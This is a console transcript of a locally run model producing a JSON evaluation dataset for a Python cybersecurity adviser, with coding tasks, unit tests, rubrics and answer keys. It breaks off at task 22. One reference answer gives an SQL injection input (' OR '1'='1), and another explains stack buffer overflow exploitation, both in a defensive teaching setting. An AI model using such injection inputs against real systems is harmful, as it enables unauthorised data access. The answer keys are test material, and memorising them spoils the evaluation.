@@ -1,0 +1,1179 @@
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
+
+PS C:\Users\rbenson1> ollama run gemma4:31b
+pulling manifest
+pulling 6357a8a2d521: 100% ▕██████████████████████████████████████████████████████████▏ 1.2 GB
+pulling cd20f2b3f2e3: 100% ▕██████████████████████████████████████████████████████████▏  18 GB
+pulling 9ec411cf75f3: 100% ▕██████████████████████████████████████████████████████████▏ 514 MB
+pulling 094d707563aa: 100% ▕██████████████████████████████████████████████████████████▏  242 B
+verifying sha256 digest
+writing manifest
+success
+>>> You are designing an evaluation dataset in order to compare locally hosted language models for a software engineerin
+... g project.
+...
+... Project context: The developer aims to deploy, troubleshoot, test and enhance an existing Python-based cybersecurity
+...  adviser (called Fortis).
+...
+... You must generate 25 independent evaluation tasks:
+...
+... 7 tasks that assess Python coding and debugging
+... 6 tasks that assess technical reasoning
+... 5 tasks that assess cybersecurity analysis
+... 4 tasks that assess factual reliability
+... 3 tasks that assess instruction-following
+... Requirements:
+...
+... Use self-contained examples.
+... Do not assume access to the actual code or Fortis repository.
+... Include a clear expected answer for every task.
+... For coding tasks, include executable Python unit tests.
+... For cybersecurity tasks, include a marking rubric with objectively verifiable criteria.
+... Include questions with deliberately insufficient information to test hallucination behaviour.
+... Include at least two tasks involving multiple related Python files.
+... Avoid subjective questions without marking criteria.
+... Do not use existing benchmark questions verbatim.
+... Keep task difficulty realistic for a final year undergraduate software engineer.
+... For coding tasks, specify any required function signatures, input/output behaviour, permitted dependencies and edge
+... cases. Provide unit tests separately from the candidate prompt. This is so models can be tested uniformly.
+... clearly seperate model-facing prompts from the reference answer, unit tests, scoring etc.
+... Each question must be model-neutral without any in particular being favoured. Identities will be hidden during evalu
+... ation.
+... For coding tasks, provide executable pytest unit tests and specify expected Python filenames, function signatures an
+... d permitted imports. The candidate-facing prompt must contain all information necessary to implement the solution (b
+... ut must not include the tests or reference solution).
+... Ensure each task can be evaluated independently. For coding tasks, include a machine-readable expected filename and
+... unit tests. For other tasks, provide explicit marking criteria that can be scored against the reference answer.
+... For each task provide:
+...
+... A Unique ID (1-25)
+... Its Category (What the task evaluates)
+... Its Difficulty (1-5 where 5 is the highest)
+... Prompt
+... Reference answer
+... Scoring criteria
+... Maximum score
+... Validation method
+... Return the dataset in structured JSON format without any additional text.
+...
+... Do not invent references or claim that any generated questions have been independently validated.
+Thinking...
+Evaluation dataset for comparing local LLMs for a software engineering project (Fortis: Python-based cybersecurity
+adviser).
+25 tasks total.
+
+        *   7 Python coding & debugging.
+        *   6 Technical reasoning.
+        *   5 Cybersecurity analysis.
+        *   4 Factual reliability.
+        *   3 Instruction-following.
+
+        *   Self-contained examples.
+        *   No access to existing codebase.
+        *   Clear expected answers.
+        *   Executable Python unit tests (pytest) for coding tasks.
+        *   Marking rubric for cyber tasks.
+        *   Include "insufficient information" questions (hallucination check).
+        *   Include $\ge 2$ tasks with multiple files.
+        *   No subjective questions.
+        *   No verbatim benchmark questions.
+        *   Difficulty: Final year undergrad software engineer.
+        *   Coding specifics: Function signatures, I/O, dependencies, edge cases.
+        *   Separation: Prompt vs. Reference/Tests/Scoring.
+        *   Model-neutral prompts.
+        *   JSON format only.
+
+    *   *Coding (7):*
+        1.  Single file: String parsing for log files. (Easy)
+        2.  Single file: Rate limiting decorator. (Medium)
+        3.  Single file: Fix a bug in a recursive directory crawler. (Medium)
+        4.  Multi-file: API client + Config loader. (Hard)
+        5.  Multi-file: Database wrapper + Model. (Hard)
+        6.  Single file: Implementation of a specific sliding window algorithm for traffic analysis. (Medium)
+        7.  Single file: Fixing a race condition in a Python `threading` script. (Hard)
+
+    *   *Technical Reasoning (6):*
+        8.  Comparing two concurrency models (Asyncio vs Threading) for a specific scenario. (Medium)
+        9.  Reasoning about time/space complexity of a specific cybersecurity algorithm. (Medium)
+        10. Debugging a hypothetical logic error in a distributed system state machine. (Hard)
+        11. Explaining how a specific Python memory management feature affects performance in a long-running
+process. (Medium)
+        12. Analyzing a dependency conflict scenario in a `requirements.txt` and proposing a resolution. (Easy)
+        13. Designing a data structure for a real-time alert system with specific constraints. (Medium)
+
+    *   *Cybersecurity Analysis (5):*
+        14. Analyzing a provided snippet of Python code for an SQL injection vulnerability. (Medium)
+        15. Evaluating a JWT implementation for common flaws (e.g., "none" algorithm). (Medium)
+        16. Interpreting a PCAP-like summary to detect a port scan. (Easy)
+        17. Assessing a configuration file for AWS S3 buckets for security misconfigurations. (Easy)
+        18. Analyzing a Python script for a potential Buffer Overflow (via `ctypes`) or similar memory unsafety.
+(Hard)
+
+    *   *Factual Reliability (4):*
+        19. Asking about a non-existent Python library "Cybershield-Py" (Hallucination test). (Easy)
+        20. Explaining the specific difference between two RFCs (e.g., RFC 7519 vs 7515). (Medium)
+        21. Asking for the exact current version of a specific niche library without providing the context. (Easy)
+        22. Detailing the mechanism of a specific known CVE (e.g., Log4j - though Python focused, the prompt
+should be about the vulnerability's nature). (Medium)
+
+    *   *Instruction Following (3):*
+        23. Transform a JSON list of vulnerabilities into a specific Markdown table format with strictly defined
+columns. (Easy)
+        24. Refactor a piece of code while adhering to 5 strict constraints (e.g., no `for` loops, max 3
+variables, specific naming convention). (Medium)
+        25. Write a summary of a technical report but only use sentences of exactly 10 words or fewer. (Hard)
+
+    *   *Coding tasks need:* `filename`, `signature`, `imports`, `pytest` code.
+    *   *Cyber tasks need:* Rubric.
+    *   *JSON format:* Each entry has ID, Category, Difficulty, Prompt, Reference Answer, Scoring Criteria, Max
+Score, Validation Method.
+
+    *   *Constraint Check:* Did I include multiple files? Yes (Tasks 4 & 5).
+    *   *Constraint Check:* Did I include insufficient info? Yes (Task 19).
+    *   *Constraint Check:* Are prompts model-neutral? Yes.
+    *   *Constraint Check:* Are unit tests provided separately from prompts? Yes.
+
+    *   *Task 4 (Multi-file):* File A: `config_loader.py`, File B: `api_client.py`. Prompt asks to implement the
+client using the loader.
+    *   *Task 5 (Multi-file):* File A: `db_interface.py`, File B: `query_builder.py`. Prompt asks to implement a
+specific query execution flow.
+
+    *   *Formatting:* Ensure JSON is valid.
+    *   *Consistency:* Ensure the difficulty levels (1-5) are mapped correctly to the undergrad level.
+...done thinking.
+
+```json
+[
+  {
+    "id": 1,
+    "category": "Python coding and debugging",
+    "difficulty": 2,
+    "prompt": "Implement a function `parse_security_logs` that takes a list of log strings and returns a
+dictionary. Each log string is in the format 'TIMESTAMP | LEVEL | MESSAGE'. The function should count the
+occurrences of each log level (e.g., INFO, WARNING, ERROR). \n\nRequirements:\n- Function signature: `def
+parse_security_logs(logs: list[str]) -> dict[str, int]:`\n- Permitted imports: None.\n- Edge cases: Handle empty
+lists and log strings that do not follow the expected format by ignoring them.\n- Input: ['2023-10-01 10:00 | INFO
+| System start', '2023-10-01 10:01 | ERROR | Login failed', 'invalid line', '2023-10-01 10:02 | ERROR |
+Timeout']\n- Expected Output: {'INFO': 1, 'ERROR': 2}",
+    "reference_answer": "def parse_security_logs(logs: list[str]) -> dict[str, int]:\n    counts = {}\n    for log
+in logs:\n        parts = log.split(' | ')\n        if len(parts) == 3:\n            level = parts[1]\n
+counts[level] = counts.get(level, 0) + 1\n    return counts",
+    "scoring_criteria": "Correctness of logic, handling of invalid lines, adherence to function signature.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_1.py",
+      "code": "import pytest\nfrom solution import parse_security_logs\n\ndef test_standard():\n    assert
+parse_security_logs(['2023-10-01 10:00 | INFO | System start', '2023-10-01 10:01 | ERROR | Login failed',
+'2023-10-01 10:02 | ERROR | Timeout']) == {'INFO': 1, 'ERROR': 2}\n\ndef test_invalid_lines():\n    assert
+parse_security_logs(['valid | INFO | msg', 'bad_line', 'another | bad']) == {'INFO': 1}\n\ndef test_empty():\n
+assert parse_security_logs([]) == {}"
+    }
+  },
+  {
+    "id": 2,
+    "category": "Python coding and debugging",
+    "difficulty": 3,
+    "prompt": "Create a Python decorator called `rate_limit` that limits a function to be called no more than once
+every 'n' seconds. If the function is called too quickly, it should raise a `RuntimeError` with the message 'Rate
+limit exceeded'.\n\nRequirements:\n- Function signature: `def rate_limit(seconds: int):`\n- Permitted imports:
+`time`, `functools`.\n- The decorator must maintain state across multiple calls to the decorated function.\n- Edge
+cases: Ensure it works for multiple different functions independently.",
+    "reference_answer": "import time\nfrom functools import wraps\n\ndef rate_limit(seconds: int):\n    def
+decorator(func):\n        last_called = 0\n        @wraps(func)\n        def wrapper(*args, **kwargs):\n
+ nonlocal last_called\n            current_time = time.time()\n            if current_time - last_called <
+seconds:\n                raise RuntimeError('Rate limit exceeded')\n            last_called = current_time\n
+      return func(*args, **kwargs)\n        return wrapper\n    return decorator",
+    "scoring_criteria": "Correct state management (nonlocal or closure), correct time calculation, correct
+exception raised.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_2.py",
+      "code": "import pytest\nimport time\nfrom solution import rate_limit\n\ndef test_rate_limit_success():\n
+@rate_limit(1)\n    def test_fn(): return True\n    assert test_fn() is True\n    time.sleep(1.1)\n    assert
+test_fn() is True\n\ndef test_rate_limit_failure():\n    @rate_limit(10)\n    def test_fn(): return True\n
+test_fn()\n    with pytest.raises(RuntimeError, match='Rate limit exceeded'):\n        test_fn()"
+    }
+  },
+  {
+    "id": 3,
+    "category": "Python coding and debugging",
+    "difficulty": 3,
+    "prompt": "The following function is intended to recursively find all files with a specific extension in a
+directory tree, but it contains a bug that causes it to crash when encountering a directory it doesn't have
+permission to access. Fix the function to gracefully skip directories it cannot access.\n\n```python\nimport
+os\n\ndef find_files(directory, extension):\n    files = []\n    for item in os.listdir(directory):\n        path
+= os.path.join(directory, item)\n        if os.path.isdir(path):\n            files.extend(find_files(path,
+extension))\n        elif path.endswith(extension):\n            files.append(path)\n    return
+files\n```\n\nRequirements:\n- Keep the recursive structure.\n- Function signature: `def find_files(directory:
+str, extension: str) -> list[str]:`\n- Permitted imports: `os`.",
+    "reference_answer": "import os\n\ndef find_files(directory, extension):\n    files = []\n    try:\n        items = os.listdir(directory)\n    except PermissionError:\n        return []\n    for item in items:\n        path = os.path.join(directory, item)\n        if
+os.path.isdir(path):\n            files.extend(find_files(path, extension))\n        elif path.endswith(extension):\n            files.append(path)\n    return files",
+    "scoring_criteria": "Correct placement of try-except block to catch PermissionError during os.listdir.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_3.py",
+      "code": "import pytest\nimport os\nfrom solution import find_files\n\ndef test_find_files_basic(tmp_path):\n    d = tmp_path / 'sub'\n    d.mkdir()\n    (d / 'test.txt').write_text('hi')\n    assert len(find_files(str(tmp_path), '.txt')) == 1\n\ndef
+test_permission_handling(monkeypatch):\n    def mock_listdir(path):\n        raise PermissionError('Denied')\n    monkeypatch.setattr(os, 'listdir', mock_listdir)\n    assert find_files('/fake/path', '.txt') == []"
+    }
+  },
+  {
+    "id": 4,
+    "category": "Python coding and debugging",
+    "difficulty": 4,
+    "prompt": "You are implementing a modular API client. You must create two files: `config_loader.py` and `api_client.py`.\n\nFile 1: `config_loader.py`\nImplement a class `ConfigLoader` with a method `get_config(key: str)` that returns a value from a hardcoded dictionary
+`{'api_key': 'SECRET_123', 'timeout': '30'}`. If the key is missing, return None.\n\nFile 2: `api_client.py`\nImplement a class `FortisClient` that takes an instance of `ConfigLoader` in its constructor. It should have a method `fetch_data(endpoint: str)` that returns a
+string: 'Fetching [endpoint] with key [api_key]'. The `api_key` must be retrieved from the `ConfigLoader` instance. If the key is None, it should return 'Authentication Error'.\n\nRequirements:\n- Use type hinting.\n- Permitted imports: None.",
+    "reference_answer": "--- config_loader.py ---\nclass ConfigLoader:\n    def __init__(self):\n        self._config = {'api_key': 'SECRET_123', 'timeout': '30'}\n    def get_config(self, key: str) -> str | None:\n        return self._config.get(key)\n\n--- api_client.py
+---\nfrom config_loader import ConfigLoader\n\nclass FortisClient:\n    def __init__(self, loader: ConfigLoader):\n        self.loader = loader\n    def fetch_data(self, endpoint: str) -> str:\n        key = self.loader.get_config('api_key')\n        if key is None:\n
+     return 'Authentication Error'\n        return f'Fetching {endpoint} with key {key}'",
+    "scoring_criteria": "Correct inter-file dependency, correct handling of missing config, adherence to requested string formats.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_4.py",
+      "code": "import pytest\nfrom config_loader import ConfigLoader\nfrom api_client import FortisClient\n\ndef test_client_success():\n    loader = ConfigLoader()\n    client = FortisClient(loader)\n    assert client.fetch_data('/status') == 'Fetching /status with key
+SECRET_123'\n\ndef test_client_fail():\n    class MockLoader:\n        def get_config(self, k): return None\n    client = FortisClient(MockLoader())\n    assert client.fetch_data('/status') == 'Authentication Error'"
+    }
+  },
+  {
+    "id": 5,
+    "category": "Python coding and debugging",
+    "difficulty": 4,
+    "prompt": "Implement a data pipeline across two files: `query_builder.py` and `db_executor.py`.\n\nFile 1: `query_builder.py`\nImplement a class `QueryBuilder` with a method `build_select(table: str, columns: list[str]) -> str`. It should return a string in the format
+'SELECT col1, col2 FROM table'.\n\nFile 2: `db_executor.py`\nImplement a class `DBExecutor` with a method `execute(query: str) -> list[dict]`. For this simulation, if the query is 'SELECT * FROM users', it should return `[{'id': 1, 'name': 'Admin'}]`. For any other query,
+it should return an empty list `[]`.\n\nRequirements:\n- Use type hinting.\n- Permitted imports: None.",
+    "reference_answer": "--- query_builder.py ---\nclass QueryBuilder:\n    def build_select(self, table: str, columns: list[str]) -> str:\n        cols = ', '.join(columns)\n        return f'SELECT {cols} FROM {table}'\n\n--- db_executor.py ---\nclass DBExecutor:\n    def
+execute(self, query: str) -> list[dict]:\n        if query == 'SELECT * FROM users':\n            return [{'id': 1, 'name': 'Admin'}]\n        return []",
+    "scoring_criteria": "Correct string interpolation in QueryBuilder, exact match for the simulated return value in DBExecutor.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_5.py",
+      "code": "from query_builder import QueryBuilder\nfrom db_executor import DBExecutor\n\ndef test_pipeline():\n    qb = QueryBuilder()\n    db = DBExecutor()\n    q = qb.build_select('users', ['*'])\n    assert q == 'SELECT * FROM users'\n    assert db.execute(q) ==
+[{'id': 1, 'name': 'Admin'}]\n\ndef test_empty_res():\n    db = DBExecutor()\n    assert db.execute('SELECT * FROM logs') == []"
+    }
+  },
+  {
+    "id": 6,
+    "category": "Python coding and debugging",
+    "difficulty": 3,
+    "prompt": "Implement a function `calculate_traffic_burst` that uses a sliding window approach to find the maximum number of requests in any 5-second window. \n\nRequirements:\n- Function signature: `def calculate_traffic_burst(timestamps: list[float]) -> int:`\n-
+`timestamps` is a sorted list of floats representing seconds from start.\n- The window is inclusive: [t, t + 5].\n- Permitted imports: None.\n- Example: `[1.0, 1.1, 1.2, 6.1, 6.2]` should return 3 (the window [1.0, 6.0] contains 3 requests).",
+    "reference_answer": "def calculate_traffic_burst(timestamps: list[float]) -> int:\n    if not timestamps:\n        return 0\n    max_burst = 0\n    left = 0\n    for right in range(len(timestamps)):\n        while timestamps[right] - timestamps[left] > 5:\n
+left += 1\n        max_burst = max(max_burst, right - left + 1)\n    return max_burst",
+    "scoring_criteria": "Correct sliding window logic, O(n) complexity, handling of empty lists.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_6.py",
+      "code": "from solution import calculate_traffic_burst\n\ndef test_burst_basic():\n    assert calculate_traffic_burst([1.0, 1.1, 1.2, 6.1, 6.2]) == 3\n\ndef test_burst_empty():\n    assert calculate_traffic_burst([]) == 0\n\ndef test_burst_single():\n    assert
+calculate_traffic_burst([1.0]) == 1\n\ndef test_burst_wide():\n    assert calculate_traffic_burst([1.0, 10.0, 20.0]) == 1"
+    }
+  },
+  {
+    "id": 7,
+    "category": "Python coding and debugging",
+    "difficulty": 5,
+    "prompt": "You have a shared resource (a counter) accessed by multiple threads. The current implementation has a race condition. Fix it using a threading lock.\n\n```python\nimport threading\n\nclass SecureCounter:\n    def __init__(self):\n        self.value = 0\n\n
+def increment(self):\n        temp = self.value\n        # Simulate some processing\n        self.value = temp + 1\n```\n\nRequirements:\n- Ensure that `increment` is thread-safe.\n- Use `threading.Lock`.\n- Function signature: `def increment(self):`\n- Permitted imports:
+`threading`.",
+    "reference_answer": "import threading\n\nclass SecureCounter:\n    def __init__(self):\n        self.value = 0\n        self._lock = threading.Lock()\n\n    def increment(self):\n        with self._lock:\n            temp = self.value\n            self.value = temp +
+1",
+    "scoring_criteria": "Correct instantiation of the lock in __init__, correct use of the lock (via context manager or acquire/release) in the increment method.",
+    "max_score": 10,
+    "validation_method": "pytest",
+    "unit_tests": {
+      "filename": "test_task_7.py",
+      "code": "import threading\nfrom solution import SecureCounter\n\ndef test_thread_safety():\n    counter = SecureCounter()\n    threads = []\n    for _ in range(100):\n        t = threading.Thread(target=counter.increment)\n        threads.append(t)\n
+t.start()\n    for t in threads:\n        t.join()\n    assert counter.value == 100"
+    }
+  },
+  {
+    "id": 8,
+    "category": "Technical reasoning",
+    "difficulty": 3,
+    "prompt": "A developer is choosing between using `asyncio` and `threading` for a Python-based cybersecurity scanner that needs to check 1,000 different IP addresses for an open port. \n\nExplain which approach is more appropriate for this specific scenario and why.
+Contrast the two in terms of resource overhead and the nature of the bottleneck (I/O vs CPU).",
+    "reference_answer": "asyncio is more appropriate. \n1. Nature of Bottleneck: This is an I/O-bound task (waiting for network responses), not a CPU-bound task. \n2. Resource Overhead: threading creates a native OS thread for each worker, which consumes significant memory
+(stack size) and incurs context-switching overhead. asyncio uses a single-threaded event loop to manage concurrent tasks via non-blocking I/O, allowing it to handle thousands of connections with much lower memory overhead. \n3. Scalability: Spawning 1,000 threads might
+exceed OS limits or degrade performance, whereas 1,000 asyncio coroutines are lightweight.",
+    "scoring_criteria": "Identification of asyncio as the choice (2pts), identification of I/O-bound nature (3pts), comparison of memory/overhead (3pts), mention of event loop vs OS threads (2pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 9,
+    "category": "Technical reasoning",
+    "difficulty": 3,
+    "prompt": "Analyze the time and space complexity of the following algorithm used for detecting duplicate packets in a stream. \n\n```python\ndef detect_duplicates(packet_hashes):\n    seen = set()\n    duplicates = []\n    for h in packet_hashes:\n        if h in
+seen:\n            duplicates.append(h)\n        else:\n            seen.add(h)\n    return duplicates\n```\n\nProvide the Big O notation for both time and space complexity and justify your answer.",
+    "reference_answer": "Time Complexity: O(n), where n is the number of packets in packet_hashes. This is because the algorithm iterates through the list once, and set lookups/insertions in Python are O(1) on average.\nSpace Complexity: O(n). In the worst case (no
+duplicates), the 'seen' set will grow to store every single hash from the input list.",
+    "scoring_criteria": "Correct Time Complexity O(n) with justification (5pts), Correct Space Complexity O(n) with justification (5pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 10,
+    "category": "Technical reasoning",
+    "difficulty": 4,
+    "prompt": "Consider a distributed system where three nodes (A, B, C) use a simplified leader election mechanism. The rule is: 'The node with the highest ID becomes leader. If a node detects the leader is down, it broadcasts its ID. The node that receives a higher ID
+than its own defers to that node.' \n\nScenario: Node C (ID: 3) is the leader. Node C crashes. Simultaneously, Node A (ID: 1) and Node B (ID: 2) detect the crash and broadcast their IDs. Describe the step-by-step process of how the new leader is determined and what happens
+if Node A's broadcast reaches Node B before Node B's broadcast reaches Node A.",
+    "reference_answer": "1. Detection: A and B both detect C is down.\n2. Broadcasting: A sends '1', B sends '2'.\n3. Interaction: \n   - Node B receives '1' from A. Since 2 > 1, B ignores A's claim and maintains its own candidacy.\n   - Node A receives '2' from B. Since 2
+> 1, A defers to B.\n4. Conclusion: Node B becomes the leader because it has the highest remaining ID (2 > 1). The order of arrival does not change the result because the rule is based on the immutable ID value, ensuring convergence to the node with the highest ID.",
+    "scoring_criteria": "Step-by-step logical flow (4pts), Correct identification of Node B as leader (3pts), Correct reasoning on ID comparison (3pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 11,
+    "category": "Technical reasoning",
+    "difficulty": 3,
+    "prompt": "Explain how Python's Global Interpreter Lock (GIL) affects the performance of a cybersecurity tool that performs both heavy packet decryption (CPU intensive) and simultaneous logging to a remote server (I/O intensive). How would you architect the tool to
+bypass the GIL's limitations?",
+    "reference_answer": "Effect: The GIL prevents multiple native threads from executing Python bytecodes at once. The CPU-intensive decryption will block other threads from running, meaning the I/O logging may be delayed, and the decryption cannot be parallelized across
+multiple CPU cores using threading.\nArchitecture: To bypass this, use the `multiprocessing` module. By spawning separate processes, each gets its own Python interpreter and GIL, allowing decryption to happen in parallel on multiple cores. The I/O logging can be handled by
+a separate process or via `asyncio` within the main process to ensure it doesn't block.",
+    "scoring_criteria": "Explanation of GIL blocking CPU tasks (4pts), Identification of the impact on parallelization (3pts), Proposal of `multiprocessing` as the solution (3pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 12,
+    "category": "Technical reasoning",
+    "difficulty": 2,
+    "prompt": "You have a `requirements.txt` file with the following dependencies:\n- `requests==2.25.1`\n- `cryptography==3.4.7`\n- `pyOpenSSL==21.0.0`\n\nUpon installation, you get a conflict: `pyOpenSSL 21.0.0` requires `cryptography >= 3.4.8`. \n\nProvide a technical
+strategy to resolve this conflict while ensuring the project remains stable. Which dependency should be prioritized for an update and why?",
+    "reference_answer": "Strategy: Update the `cryptography` library to a version that satisfies `pyOpenSSL` while remaining compatible with `requests`.\nPriority: Prioritize updating `cryptography` to at least `3.4.8`. \nReasoning: `pyOpenSSL` has a strict minimum version
+requirement for `cryptography` (a hard dependency). `requests` generally has broader compatibility ranges for its dependencies. Updating a low-level security library like `cryptography` is often necessary for both compatibility and patching known vulnerabilities.",
+    "scoring_criteria": "Proposed a valid resolution (updating cryptography) (5pts), Correct reasoning regarding hard dependencies vs general compatibility (5pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 13,
+    "category": "Technical reasoning",
+    "difficulty": 4,
+    "prompt": "Design a data structure for a real-time security alert system. The system must support two operations with the following constraints:\n1. `add_alert(alert_id, priority)`: Adds a new alert. (Must be fast)\n2. `get_highest_priority()`: Returns and removes the
+alert with the highest priority value. (Must be fast)\n\nSpecify the data structure you would use, the time complexity for both operations, and why this is superior to a simple sorted list.",
+    "reference_answer": "Data Structure: Max-Priority Queue (implemented via a Binary Heap).\nTime Complexity:\n- `add_alert`: O(log n) to maintain heap properties.\n- `get_highest_priority`: O(log n) to remove the root and re-heapify.\nSuperiority: A simple sorted list
+would require O(n) for insertion (to maintain order) or O(n log n) for sorting after every insertion. While a sorted list allows O(1) retrieval of the max element, the insertion cost makes it inefficient for a real-time stream of alerts compared to a heap.",
+    "scoring_criteria": "Correct choice of Max-Heap/Priority Queue (4pts), Correct time complexities (3pts), Correct contrast with sorted list (3pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 14,
+    "category": "Cybersecurity analysis",
+    "difficulty": 3,
+    "prompt": "Analyze the following Python snippet for a potential vulnerability and suggest a fix.\n\n```python\nimport sqlite3\n\ndef get_user_details(username):\n    conn = sqlite3.connect('users.db')\n    cursor = conn.cursor()\n    query = f\"SELECT * FROM users WHERE
+username = '{username}'\"\n    cursor.execute(query)\n    return cursor.fetchone()\n```",
+    "reference_answer": "Vulnerability: SQL Injection. The code uses an f-string to embed the `username` variable directly into the SQL query. An attacker could provide a username like `' OR '1'='1`, which would alter the query to `SELECT * FROM users WHERE username = '' OR
+'1'='1'`, potentially returning all users in the database.\nFix: Use parameterized queries.\n```python\nquery = \"SELECT * FROM users WHERE username = ?\"\ncursor.execute(query, (username,))\n```",
+    "scoring_criteria": "Correctly identifies SQL Injection (5pts), explains the mechanism of the attack (3pts), provides the correct parameterized fix (2pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 15,
+    "category": "Cybersecurity analysis",
+    "difficulty": 3,
+    "prompt": "A developer is using the `PyJWT` library to implement authentication. They use the following code:\n\n```python\nimport jwt\n\ndef verify_token(token, secret_key):\n    return jwt.decode(token, secret_key, options={'verify_signature': False})\n```\n\nEvaluate
+the security of this implementation. Is it safe? If not, why?",
+    "reference_answer": "No, this is highly unsafe. Setting `verify_signature: False` explicitly tells the library to skip the cryptographic verification of the token's signature. This allows an attacker to modify the payload (e.g., change the user ID or role to 'admin')
+and send the token back to the server. The server will trust the modified payload as long as it is valid JSON, completely bypassing the authentication mechanism.",
+    "scoring_criteria": "Identification that it is unsafe (2pts), explanation that the signature is not being verified (4pts), explanation of the impact (payload tampering/privilege escalation) (4pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 16,
+    "category": "Cybersecurity analysis",
+    "difficulty": 2,
+    "prompt": "You are reviewing a network log summary. You see the following patterns from a single source IP (192.168.1.50) over a 2-second window:\n- 192.168.1.50 -> 10.0.0.1:21 (SYN)\n- 192.168.1.50 -> 10.0.0.1:22 (SYN)\n- 192.168.1.50 -> 10.0.0.1:23 (SYN)\n-
+192.168.1.50 -> 10.0.0.1:25 (SYN)\n- 192.168.1.50 -> 10.0.0.1:80 (SYN)\n- 192.168.1.50 -> 10.0.0.1:443 (SYN)\n\nWhat is the most likely activity occurring here? Justify your answer.",
+    "reference_answer": "The activity is a Port Scan. \nJustification: A single source IP is sending SYN packets to multiple different ports (21, 22, 23, 25, 80, 443) on a single destination IP in a very short timeframe. This is a classic pattern used by attackers to
+discover which services are open and listening on a target host.",
+    "scoring_criteria": "Correct identification as 'Port Scan' (5pts), correct justification mentioning single source/multiple ports/short time (5pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 17,
+    "category": "Cybersecurity analysis",
+    "difficulty": 2,
+    "prompt": "Review the following AWS S3 Bucket configuration snippet (simplified JSON) and identify the security risk:\n\n```json\n{\n  \"Version\": \"2012-10-17\",\n  \"Statement\": [\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\":
+\"s3:GetObject\",\n      \"Resource\": \"arn:aws:s3:::fortis-public-logs/*\"\n    }\n  ]\n}\n```",
+    "reference_answer": "The security risk is 'Public Read Access'. The `Principal: \"*\"` combined with `Effect: \"Allow\"` and `Action: \"s3:GetObject\"` means that anyone on the internet can read the files in the `fortis-public-logs` bucket without any authentication. If
+these logs contain sensitive data (PII, internal IPs, tokens), it constitutes a data leak.",
+    "scoring_criteria": "Identification of public access (5pts), mention of the `Principal: \"*\"` field (3pts), explanation of potential data leak (2pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 18,
+    "category": "Cybersecurity analysis",
+    "difficulty": 4,
+    "prompt": "In Python, the `ctypes` library allows calling functions in shared libraries (C code). Consider a scenario where a Python script uses `ctypes` to pass a user-provided string to a C function `void process_data(char *input)` that uses `strcpy` internally
+without checking the length of `input`. \n\nExplain the potential vulnerability that occurs in the C layer and how a Python-based attacker could trigger it.",
+    "reference_answer": "Vulnerability: Buffer Overflow. In the C layer, `strcpy` does not check the size of the destination buffer. If the `input` string provided by the Python script is larger than the allocated buffer in the C function, it will overwrite adjacent memory
+on the stack.\nTrigger: A Python attacker can create a string of excessive length (e.g., thousands of 'A' characters) and pass it to the `process_data` function via `ctypes`. This could overwrite the return address on the stack, potentially allowing the attacker to redirect
+execution flow to malicious shellcode (Remote Code Execution).",
+    "scoring_criteria": "Correct identification of Buffer Overflow (4pts), explanation of `strcpy` failing to check length (3pts), explanation of overwriting the stack/return address (3pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 19,
+    "category": "Factual reliability",
+    "difficulty": 2,
+    "prompt": "Explain the primary purpose of the `Cybershield-Py` library in Python and provide an example of how to initialize its main Guard class.",
+    "reference_answer": "There is no widely recognized or standard Python library called 'Cybershield-Py'.",
+    "scoring_criteria": "The model must state that the library does not exist or it is not a known library. Any attempt to invent a purpose or provide fake code for it is a hallucination.",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 20,
+    "category": "Factual reliability",
+    "difficulty": 3,
+    "prompt": "What is the specific difference between RFC 7519 and RFC 7515 in the context of JSON Web Tokens (JWT)?",
+    "reference_answer": "RFC 7519 defines the JSON Web Token (JWT) standard itself—the structure of the token (header, payload, signature) and its purpose as a compact, URL-safe means of representing claims. RFC 7515 defines JSON Web Signature (JWS), which is the specific
+mechanism used to sign the JWTs defined in RFC 7519 to ensure their integrity and authenticity.",
+    "scoring_criteria": "Correctly attributes RFC 7519 to JWT structure (5pts) and RFC 7515 to the signing mechanism/JWS (5pts).",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 21,
+    "category": "Factual reliability",
+    "difficulty": 2,
+    "prompt": "What is the exact current stable version of the `scapy` library on PyPI as of today?",
+    "reference_answer": "The model should state that it does not have real-time access to PyPI and cannot provide the 'exact' current version without browsing the web, or it should provide the last known version from its training data while explicitly stating the date of
+that data.",
+    "scoring_criteria": "Full marks for acknowledging the lack of real-time data. Partial marks for providing a version with a clear disclaimer. Zero marks for providing a version and claiming it is the current one with 100% certainty.",
+    "max_score": 10,
+    "validation_method": "manual_rubric"
+  },
+  {
+    "id": 22,
+    "category": "Factual reliability",
+    "difficulty": 3,
+    "prompt": "Describe the mechanism of the Log4Shell (CVE-2021-44228) vulnerability. Even though it is a Java vulnerability, explain the core technical flaw that allowed for Remote Code Execution (RCE).",
